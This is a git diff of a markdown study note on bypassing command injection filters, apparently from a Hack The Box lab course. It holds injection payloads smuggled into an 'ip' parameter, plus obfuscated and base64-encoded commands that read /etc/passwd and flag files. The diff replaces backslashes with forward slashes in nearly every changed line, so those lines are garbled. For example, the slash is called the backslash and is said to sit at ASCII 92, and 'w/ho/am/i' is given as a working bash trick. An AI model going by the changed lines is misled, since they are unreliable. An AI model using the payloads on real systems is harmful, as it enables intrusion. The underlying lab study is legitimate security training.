@@ -1,4 +1,4 @@
----
+﻿---
 icon: shield-halved
 ---
 
@@ -143,7 +143,7 @@ As we can see, the command was successfully executed without having spaces in it
 
 ## Bypassing Other Blacklisted Characters
 
-Besides injection operators and space characters, a very commonly blacklisted character is the slash (`/`) or backslash (`\`) character, as it is necessary to specify directories in Linux or Windows. We can utilize several techniques to produce any character we want while avoiding the use of blacklisted characters.
+Besides injection operators and space characters, a very commonly blacklisted character is the slash (`/`) or backslash (`/`) character, as it is necessary to specify directories in Linux or Windows. We can utilize several techniques to produce any character we want while avoiding the use of blacklisted characters.
 
 ### Linux
 
@@ -185,24 +185,24 @@ As we can see, we successfully bypassed the character filter this time as well.
 
 ### Windows
 
-The same concept works on Windows as well. For example, to produce a slash in `Windows Command Line (CMD)`, we can `echo` a Windows variable (`%HOMEPATH%` -> `\Users\htb-student`), and then specify a starting position (`~6` -> `\htb-student`), and finally specifying a negative end position, which in this case is the length of the username `htb-student` (`-11` -> `\`) :
+The same concept works on Windows as well. For example, to produce a slash in `Windows Command Line (CMD)`, we can `echo` a Windows variable (`%HOMEPATH%` -> `/Users/htb-student`), and then specify a starting position (`~6` -> `/htb-student`), and finally specifying a negative end position, which in this case is the length of the username `htb-student` (`-11` -> `/`) :
 
 ```bash
-C:\htb> echo %HOMEPATH:~6,-11%
+C:/htb> echo %HOMEPATH:~6,-11%
 
-\
+/
 ```
 
 We can achieve the same thing using the same variables in `Windows PowerShell`. With PowerShell, a word is considered an array, so we have to specify the index of the character we need. As we only need one character, we don't have to specify the start and end positions:
 
 ```bash
-PS C:\htb> $env:HOMEPATH[0]
+PS C:/htb> $env:HOMEPATH[0]
 
-\
+/
 
 
-PS C:\htb> $env:PROGRAMFILES[10]
-PS C:\htb>
+PS C:/htb> $env:PROGRAMFILES[10]
+PS C:/htb>
 ```
 
 We can also use the `Get-ChildItem Env:` PowerShell command to print all environment variables and then pick one of them to produce a character we need. `Try to be creative and find different commands to produce similar characters.`
@@ -212,10 +212,10 @@ We can also use the `Get-ChildItem Env:` PowerShell command to print all environ
 There are other techniques to produce the required characters without using them, like `shifting characters`. For example, the following Linux command shifts the character we pass by `1`. So, all we have to do is find the character in the ASCII table that is just before our needed character (we can get it with `man ascii`), then add it instead of `[` in the below example. This way, the last printed character would be the one we need:
 
 ```bash
-jordanmacia@htb[/htb]$ man ascii     # \ is on 92, before it is [ on 91
+jordanmacia@htb[/htb]$ man ascii     # / is on 92, before it is [ on 91
 $ echo $(tr '!-}' '"-~'<<<[)
 
-\
+/
 ```
 
 We can use PowerShell commands to achieve the same result in Windows, though they can be quite longer than the Linux ones.
@@ -291,13 +291,13 @@ As we can see, this method indeed works.
 
 ### Linux Only
 
-We can insert a few other Linux-only characters in the middle of commands, and the `bash` shell would ignore them and execute the command. These characters include the backslash `\` and the positional parameter character `$@`. This works exactly as it did with the quotes, but in this case, `the number of characters do not have to be even`, and we can insert just one of them if we want to:
+We can insert a few other Linux-only characters in the middle of commands, and the `bash` shell would ignore them and execute the command. These characters include the backslash `/` and the positional parameter character `$@`. This works exactly as it did with the quotes, but in this case, `the number of characters do not have to be even`, and we can insert just one of them if we want to:
 
 Code: bash
 
 ```bash
 who$@ami
-w\ho\am\i
+w/ho/am/i
 ```
 
 Exercise: Try the above two examples in your payload, and see if they work in bypassing the command filter. If they do not, this may indicate that you may have used a filtered character. Would you be able to bypass that as well, using the techniques we learned in the previous section?
@@ -307,7 +307,7 @@ Exercise: Try the above two examples in your payload, and see if they work in by
 There are also some Windows-only characters we can insert in the middle of commands that do not affect the outcome, like a caret (`^`) character, as we can see in the following example:
 
 ```cmd-session
-C:\htb> who^ami
+C:/htb> who^ami
 
 21y4d
 ```
@@ -324,7 +324,7 @@ ip=127.0.0.1%0a{c'a't,${PATH:0:1}home${PATH:0:1}1nj3c70r${PATH:0:1}flag.txt}
 ```
 {% endcode %}
 
-* HTB{b451c\_f1l73r5\_w0n7\_570p\_m3}
+* HTB{b451c/_f1l73r5/_w0n7/_570p/_m3}
 
 </details>
 
@@ -339,7 +339,7 @@ One command obfuscation technique we can use is case manipulation, like invertin
 If we are dealing with a Windows server, we can change the casing of the characters of the command and send it. In Windows, commands for PowerShell and CMD are case-insensitive, meaning they will execute the command regardless of what case it is written in:
 
 ```powershell-session
-PS C:\htb> WhOaMi
+PS C:/htb> WhOaMi
 
 21y4d
 ```
@@ -406,7 +406,7 @@ Tip: If you wanted to bypass a character filter with the above method, you'd hav
 The same can be applied in `Windows.` We can first reverse a string, as follows:
 
 ```powershell-session
-PS C:\htb> "whoami"[-1..-20] -join ''
+PS C:/htb> "whoami"[-1..-20] -join ''
 
 imaohw
 ```
@@ -414,7 +414,7 @@ imaohw
 We can now use the below command to execute a reversed string with a PowerShell sub-shell (`iex "$()"`), as follows:
 
 ```powershell-session
-PS C:\htb> iex "$('imaohw'[-1..-20] -join '')"
+PS C:/htb> iex "$('imaohw'[-1..-20] -join '')"
 
 21y4d
 ```
@@ -454,7 +454,7 @@ Even if some commands were filtered, like `bash` or `base64`, we could bypass th
 We use the same technique with Windows as well. First, we need to base64 encode our string, as follows:
 
 ```powershell-session
-PS C:\htb> [Convert]::ToBase64String([System.Text.Encoding]::Unicode.GetBytes('whoami'))
+PS C:/htb> [Convert]::ToBase64String([System.Text.Encoding]::Unicode.GetBytes('whoami'))
 
 dwBoAG8AYQBtAGkA
 ```
@@ -470,7 +470,7 @@ dwBoAG8AYQBtAGkA
 Finally, we can decode the b64 string and execute it with a PowerShell sub-shell (`iex "$()"`), as follows:
 
 ```powershell-session
-PS C:\htb> iex "$([System.Text.Encoding]::Unicode.GetString([System.Convert]::FromBase64String('dwBoAG8AYQBtAGkA')))"
+PS C:/htb> iex "$([System.Text.Encoding]::Unicode.GetString([System.Convert]::FromBase64String('dwBoAG8AYQBtAGkA')))"
 
 21y4d
 ```
@@ -503,7 +503,7 @@ ip=127.0.0.1%0abash<<<$(base64%09-d<<<ZmluZCAvdXNyL3NoYXJlLyB8IGdyZXAgcm9vdCB8IG
 ```
 {% endcode %}
 
-* /usr/share/mysql/debian\_create\_root\_user.sql
+* /usr/share/mysql/debian/_create/_root/_user.sql
 
 </details>
 
@@ -547,7 +547,7 @@ jordanmacia@htb[/htb]$ ./bashfuscator -c 'cat /etc/passwd'
 
 [+] Mutators used: Token/ForCode -> Command/Reverse
 [+] Payload:
- ${*/+27\[X\(} ...SNIP...  ${*~}   
+ ${*/+27/[X/(} ...SNIP...  ${*~}   
 [+] Payload size: 1664 characters
 ```
 
@@ -558,14 +558,14 @@ jordanmacia@htb[/htb]$ ./bashfuscator -c 'cat /etc/passwd' -s 1 -t 1 --no-mangli
 
 [+] Mutators used: Token/ForCode
 [+] Payload:
-eval "$(W0=(w \  t e c p s a \/ d);for Ll in 4 7 2 1 8 3 2 4 8 5 7 6 6 0 9;{ printf %s "${W0[$Ll]}";};)"
+eval "$(W0=(w /  t e c p s a // d);for Ll in 4 7 2 1 8 3 2 4 8 5 7 6 6 0 9;{ printf %s "${W0[$Ll]}";};)"
 [+] Payload size: 104 characters
 ```
 
 We can now test the outputted command with `bash -c ''`, to see whether it does execute the intended command:
 
 ```shell-session
-jordanmacia@htb[/htb]$ bash -c 'eval "$(W0=(w \  t e c p s a \/ d);for Ll in 4 7 2 1 8 3 2 4 8 5 7 6 6 0 9;{ printf %s "${W0[$Ll]}";};)"'
+jordanmacia@htb[/htb]$ bash -c 'eval "$(W0=(w /  t e c p s a // d);for Ll in 4 7 2 1 8 3 2 4 8 5 7 6 6 0 9;{ printf %s "${W0[$Ll]}";};)"'
 
 root:x:0:0:root:/root:/bin/bash
 ...SNIP...
@@ -580,10 +580,10 @@ Exercise: Try testing the above command with our web application, to see if it c
 There is also a very similar tool that we can use for Windows called [DOSfuscation](https://github.com/danielbohannon/Invoke-DOSfuscation). Unlike `Bashfuscator`, this is an interactive tool, as we run it once and interact with it to get the desired obfuscated command. We can once again clone the tool from GitHub and then invoke it through PowerShell, as follows:
 
 ```powershell-session
-PS C:\htb> git clone https://github.com/danielbohannon/Invoke-DOSfuscation.git
-PS C:\htb> cd Invoke-DOSfuscation
-PS C:\htb> Import-Module .\Invoke-DOSfuscation.psd1
-PS C:\htb> Invoke-DOSfuscation
+PS C:/htb> git clone https://github.com/danielbohannon/Invoke-DOSfuscation.git
+PS C:/htb> cd Invoke-DOSfuscation
+PS C:/htb> Import-Module ./Invoke-DOSfuscation.psd1
+PS C:/htb> Invoke-DOSfuscation
 Invoke-DOSfuscation> help
 
 HELP MENU :: Available options shown below:
@@ -599,23 +599,23 @@ Choose one of the below options:
 We can even use `tutorial` to see an example of how the tool works. Once we are set, we can start using the tool, as follows:
 
 ```powershell-session
-Invoke-DOSfuscation> SET COMMAND type C:\Users\htb-student\Desktop\flag.txt
+Invoke-DOSfuscation> SET COMMAND type C:/Users/htb-student/Desktop/flag.txt
 Invoke-DOSfuscation> encoding
-Invoke-DOSfuscation\Encoding> 1
+Invoke-DOSfuscation/Encoding> 1
 
 ...SNIP...
 Result:
-typ%TEMP:~-3,-2% %CommonProgramFiles:~17,-11%:\Users\h%TMP:~-13,-12%b-stu%SystemRoot:~-4,-3%ent%TMP:~-19,-18%%ALLUSERSPROFILE:~-4,-3%esktop\flag.%TMP:~-13,-12%xt
+typ%TEMP:~-3,-2% %CommonProgramFiles:~17,-11%:/Users/h%TMP:~-13,-12%b-stu%SystemRoot:~-4,-3%ent%TMP:~-19,-18%%ALLUSERSPROFILE:~-4,-3%esktop/flag.%TMP:~-13,-12%xt
 ```
 
 Finally, we can try running the obfuscated command on `CMD`, and we see that it indeed works as expected:
 
 ```cmd-session
-C:\htb> typ%TEMP:~-3,-2% %CommonProgramFiles:~17,-11%:\Users\h%TMP:~-13,-12%b-stu%SystemRoot:~-4,-3%ent%TMP:~-19,-18%%ALLUSERSPROFILE:~-4,-3%esktop\flag.%TMP:~-13,-12%xt
+C:/htb> typ%TEMP:~-3,-2% %CommonProgramFiles:~17,-11%:/Users/h%TMP:~-13,-12%b-stu%SystemRoot:~-4,-3%ent%TMP:~-19,-18%%ALLUSERSPROFILE:~-4,-3%esktop/flag.%TMP:~-13,-12%xt
 
 test_flag
 ```
 
-Tip: If we do not have access to a Windows VM, we can run the above code on a Linux VM through `pwsh`. Run `pwsh`, and then follow the exact same command from above. This tool is installed by default in your \`Pwnbox\` instance. You can also find installation instructions at this [link](https://docs.microsoft.com/en-us/powershell/scripting/install/installing-powershell-core-on-linux).
+Tip: If we do not have access to a Windows VM, we can run the above code on a Linux VM through `pwsh`. Run `pwsh`, and then follow the exact same command from above. This tool is installed by default in your /`Pwnbox/` instance. You can also find installation instructions at this [link](https://docs.microsoft.com/en-us/powershell/scripting/install/installing-powershell-core-on-linux).
 
 For more on advanced obfuscation methods, you may refer to the [Secure Coding 101: JavaScript](https://academy.hackthebox.com/course/preview/secure-coding-101-javascript) module, which covers advanced obfuscations methods that can be utilized in various attacks, including the ones we covered in this module.
